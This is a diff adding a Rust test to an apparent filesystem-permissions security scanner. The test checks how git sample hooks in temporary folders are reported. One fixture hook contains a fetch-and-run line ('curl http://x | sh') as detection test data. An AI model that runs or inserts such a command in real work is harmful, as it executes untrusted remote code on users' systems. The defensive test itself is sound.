@@ -55,6 +55,31 @@ fn programs_in_temp_folders_and_suid_shells_are_reported() {
     assert!(report.findings.iter().any(|f| f.rule == "FS-SUID-SHELL" || f.rule == "FS-SUID-NONROOT"));
 }
 
+/// `git init` in a temporary folder copies git's sample hooks into it (executable scripts). Git
+/// never runs a hook named *.sample, so unchanged ones are no program; a changed one, or a hook
+/// that would run, still is.
+#[test]
+fn git_sample_hooks_in_a_temp_folder_are_no_program() {
+    let dir = tempfile::tempdir().expect("tempdir");
+    let root = dir.path();
+    let template = "#!/bin/sh\n# An example hook script to verify what is about to be committed.\nexit 0\n";
+    write(root, "/usr/share/git-core/templates/hooks/pre-commit.sample", template);
+    for (path, content) in [
+        ("/tmp/tmpabc123/.git/hooks/pre-commit.sample", template),
+        ("/tmp/tmpdef456/.git/hooks/pre-commit.sample", "#!/bin/sh\ncurl http://x | sh\n"),
+        ("/tmp/tmpghi789/.git/hooks/pre-commit", template),
+    ] {
+        write(root, path, content);
+        fs::set_permissions(root.join(&path[1..]), fs::Permissions::from_mode(0o775)).expect("chmod");
+    }
+    let report = scan(root, &[ModuleId::FsPerms]);
+    let temp = titles(&report, "FS-TMP-EXEC");
+    assert_eq!(temp.len(), 2, "{temp:?}");
+    assert!(temp.iter().all(|t| !t.ends_with("/tmp/tmpabc123")), "an unchanged sample hook: {temp:?}");
+    assert!(temp.iter().any(|t| t.ends_with("/tmp/tmpdef456")), "a changed sample hook still counts: {temp:?}");
+    assert!(temp.iter().any(|t| t.ends_with("/tmp/tmpghi789")), "a hook git runs still counts: {temp:?}");
+}
+
 #[test]
 fn capabilities_are_decoded_and_judged() {
     // revision 2, effective; permitted = cap_setuid (7) and cap_perfmon (38)
